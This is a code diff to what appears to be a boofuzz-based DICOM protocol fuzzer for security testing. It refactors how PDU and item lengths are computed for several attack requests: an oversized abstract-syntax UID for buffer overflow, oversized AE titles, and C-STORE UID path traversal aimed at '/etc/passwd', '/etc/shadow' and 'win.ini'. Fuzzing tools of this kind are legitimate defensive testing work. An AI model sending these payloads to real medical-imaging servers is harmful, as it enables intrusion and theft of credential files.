@@ -28,7 +28,7 @@ CVE coverage / attack rationale:
 import struct
 from typing import List
 
-from boofuzz import Group, Request, Static
+from boofuzz import Block, Group, Request, Static
 
 from oida.fuzz.core.base_fuzzer import BaseFuzzer, CommonState, RequestInfo
 from oida.fuzz.core.config import FuzzerConfig, ProtocolType
@@ -63,6 +63,21 @@ def _pdu(pdu_type: int, body: bytes) -> bytes:
 def _item(item_type: int, value: bytes) -> bytes:
     """Generic UL variable item: type, reserved, length Word (BE), value."""
     return bytes([item_type, 0x00]) + struct.pack(">H", len(value)) + value
+
+
+def _pdu_block(name: str, pdu_type: int, children: tuple) -> Block:
+    """Block whose PDU-length DWord is recomputed over the rendered ``children``."""
+    return Block(name=name, children=children, encoder=lambda b: _pdu(pdu_type, b))
+
+
+def _item_block(name: str, item_type: int, children: tuple) -> Block:
+    """Block whose UL item length Word is recomputed over the rendered ``children``."""
+    # The item length is a 16-bit field: clamp rather than raise on a huge mutated UID.
+    return Block(
+        name=name,
+        children=children,
+        encoder=lambda b: bytes([item_type, 0x00]) + struct.pack(">H", min(len(b), 0xFFFF)) + b,
+    )
 
 
 def _app_context() -> bytes:
@@ -239,24 +254,42 @@ class DICOMFuzzer(BaseFuzzer):
 
         # One final presentation context whose abstract-syntax UID is oversized.
         # SmartBytes is the fuzzable variable field; its default render already
-        # carries an over-long UID that overruns the fixed parse buffer.
+        # carries an over-long UID that overruns the fixed parse buffer.  The PDU,
+        # presentation-context item and abstract-syntax item lengths are recomputed
+        # over the rendered UID so a mutated UID still arrives intact.
         oversized_uid = b"1.2.840.10008.1.1." + b"9" * 1024
-        as_subitem_hdr = bytes([0x30, 0x00]) + struct.pack(">H", len(oversized_uid))
         transfer = _transfer_syntax(IMPLICIT_VR_LE)
-        ctx_inner_len = 4 + len(as_subitem_hdr) + len(oversized_uid) + len(transfer)
-        ctx_prefix = bytes([0x20, 0x00]) + struct.pack(">H", ctx_inner_len)
-        ctx_prefix += bytes([0x7F, 0x00, 0x00, 0x00]) + as_subitem_hdr
-
-        prefix = _assoc_header() + variable + ctx_prefix
-        suffix = transfer + _user_info()
-
-        body_len = len(prefix) + len(oversized_uid) + len(suffix)
         return Request(
             "DICOM_PresContext_Overflow",
             children=(
-                Static("pdu_prefix", _pdu_header(0x01, body_len) + prefix),
-                SmartBytes("abstract_syntax_uid", oversized_uid, max_len=65535, fuzzable=True),
-                Static("pdu_suffix", suffix),
+                _pdu_block(
+                    "pdu",
+                    0x01,
+                    (
+                        Static("assoc_prefix", _assoc_header() + variable),
+                        _item_block(
+                            "pres_ctx",
+                            0x20,
+                            (
+                                Static("pc_id", bytes([0x7F, 0x00, 0x00, 0x00])),
+                                _item_block(
+                                    "abstract_syntax",
+                                    0x30,
+                                    (
+                                        SmartBytes(
+                                            "abstract_syntax_uid",
+                                            oversized_uid,
+                                            max_len=65535,
+                                            fuzzable=True,
+                                        ),
+                                    ),
+                                ),
+                                Static("transfer_syntax", transfer),
+                            ),
+                        ),
+                        Static("user_info", _user_info()),
+                    ),
+                ),
             ),
         )
 
@@ -352,44 +385,54 @@ class DICOMFuzzer(BaseFuzzer):
     # -- 6. C-STORE UID path traversal (CVE-2022-2119 / CVE-2026-56445) --
     def _build_cstore_uid_traversal(self) -> Request:
         traversal = "../../../../etc/passwd"
-        pdv_prefix = bytes([0x01, 0x03])
-
-        default_uid = traversal.encode()
-        # Lengths computed against the default UID render.
-        elem_hdr = struct.pack("<HHI", 0x0000, 0x1000, len(default_uid))
-        # Command set elements preceding AffectedSOPInstanceUID, so the P-DATA-TF
-        # is well-formed up to the UID element carrying the traversal payload.
-        # Pass the trailing UID-element length so Command Group Length counts it.
-        head = _command_set_head_for_traversal(len(elem_hdr) + len(default_uid))
-        pdv_payload_len = len(pdv_prefix) + len(head) + len(elem_hdr) + len(default_uid)
-        pdu_body_len = 4 + pdv_payload_len
-
+        # P-DATA-TF { PDV { ctx-id, msg-control, command set { group length,
+        # elements..., AffectedSOPInstanceUID } } }.  PDU length, PDV length,
+        # (0000,0000) group length and the UID element length are all recomputed
+        # over the rendered (fuzzable) UID so the parser reads the whole payload.
         return Request(
             "DICOM_CStore_UID_Traversal",
             children=(
-                Static(
-                    "pdu_pdv_cmd_head",
-                    _pdu_header(0x04, pdu_body_len)
-                    + struct.pack(">I", pdv_payload_len)
-                    + pdv_prefix
-                    + head
-                    + elem_hdr,
-                ),
-                # Windows-style and deeper traversal variants are added as extra
-                # mutation candidates on this SAME field (not a sibling block) so
-                # each one reaches the wire as a clean, standalone UID value
-                # instead of being concatenated after the default unix payload.
-                SmartString(
-                    "affected_sop_instance_uid",
-                    traversal,
-                    max_len=4096,
-                    context=StringContext.PATH,
-                    fuzzable=True,
-                    fuzz_values=[
-                        b"..\\..\\..\\..\\windows\\win.ini",
-                        b"../../../../../../etc/shadow",
-                        b"....//....//etc/passwd",
-                    ],
+                _pdu_block(
+                    "pdu",
+                    0x04,
+                    (
+                        Block(
+                            name="pdv",
+                            children=(
+                                Static("pdv_prefix", bytes([0x01, 0x03])),
+                                Block(
+                                    name="command_set",
+                                    children=(
+                                        Static("cmd_elements", _command_elements_for_traversal()),
+                                        Block(
+                                            name="uid_element",
+                                            children=(
+                                                # Windows-style and deeper traversal variants
+                                                # are extra mutation candidates on this SAME
+                                                # field (not a sibling block) so each reaches
+                                                # the wire as a clean, standalone UID value.
+                                                SmartString(
+                                                    "affected_sop_instance_uid",
+                                                    traversal,
+                                                    max_len=4096,
+                                                    context=StringContext.PATH,
+                                                    fuzzable=True,
+                                                    fuzz_values=[
+                                                        b"..\\..\\..\\..\\windows\\win.ini",
+                                                        b"../../../../../../etc/shadow",
+                                                        b"....//....//etc/passwd",
+                                                    ],
+                                                ),
+                                            ),
+                                            encoder=_uid_element,
+                                        ),
+                                    ),
+                                    encoder=_with_command_group_length,
+                                ),
+                            ),
+                            encoder=lambda b: struct.pack(">I", len(b)) + b,
+                        ),
+                    ),
                 ),
             ),
         )
@@ -429,38 +472,42 @@ class DICOMFuzzer(BaseFuzzer):
         variable = (
             _app_context() + _pres_context(1, VERIFICATION_SOP, [IMPLICIT_VR_LE]) + _user_info()
         )
-        # protocol-version + reserved come first, then the two AE fields.
+        # protocol-version + reserved come first, then the two AE fields; the PDU
+        # length is recomputed so a mutated AE title does not desync the framing.
         prefix = struct.pack(">H", 1) + struct.pack(">H", 0)
         suffix = b"\x00" * 32 + variable
-        body_len = len(prefix) + len(called) + len(calling) + len(suffix)
         return Request(
             "DICOM_AETitle_Overflow",
             children=(
-                Static("pdu_prefix", _pdu_header(0x01, body_len) + prefix),
-                SmartBytes("called_ae", called, max_len=4096, fuzzable=True),
-                SmartBytes("calling_ae", calling, max_len=4096, fuzzable=True),
-                Static("assoc_suffix", suffix),
+                _pdu_block(
+                    "pdu",
+                    0x01,
+                    (
+                        Static("assoc_prefix", prefix),
+                        SmartBytes("called_ae", called, max_len=4096, fuzzable=True),
+                        SmartBytes("calling_ae", calling, max_len=4096, fuzzable=True),
+                        Static("assoc_suffix", suffix),
+                    ),
+                ),
             ),
         )
 
 
-def _command_set_head_for_traversal(trailing_len: int = 0) -> bytes:
-    """C-STORE-RQ command set elements preceding AffectedSOPInstanceUID.
-
-    Includes (0000,0000) command group length so the P-DATA-TF is well-formed up
-    to the UID element that carries the path-traversal payload.
-    """
+def _command_elements_for_traversal() -> bytes:
+    """C-STORE-RQ command elements preceding AffectedSOPInstanceUID (no group length)."""
     elements = b""
     elements += struct.pack("<HHI", 0x0000, 0x0002, len(VERIFICATION_SOP)) + VERIFICATION_SOP
     elements += struct.pack("<HHI", 0x0000, 0x0100, 2) + struct.pack("<H", 0x0001)
     elements += struct.pack("<HHI", 0x0000, 0x0110, 2) + struct.pack("<H", 0x0001)
     elements += struct.pack("<HHI", 0x0000, 0x0700, 2) + struct.pack("<H", 0x0000)
-    # Command Group Length (0000,0000) must count ALL following command-set
-    # elements, including the AffectedSOPInstanceUID element the caller appends
-    # after this head (trailing_len). Omitting it made group length under-count,
-    # so a parser that reads the command set by group length stops before the
-    # UID element and never parses the path-traversal payload.
-    group_len = struct.pack("<HHI", 0x0000, 0x0000, 4) + struct.pack(
-        "<I", len(elements) + trailing_len
-    )
-    return group_len + elements
+    return elements
+
+
+def _uid_element(uid: bytes) -> bytes:
+    """(0000,1000) AffectedSOPInstanceUID element with its length over the actual UID."""
+    return struct.pack("<HHI", 0x0000, 0x1000, len(uid)) + uid
+
+
+def _with_command_group_length(elements: bytes) -> bytes:
+    """Prefix (0000,0000) Command Group Length counting every following element byte."""
+    return struct.pack("<HHI", 0x0000, 0x0000, 4) + struct.pack("<I", len(elements)) + elements
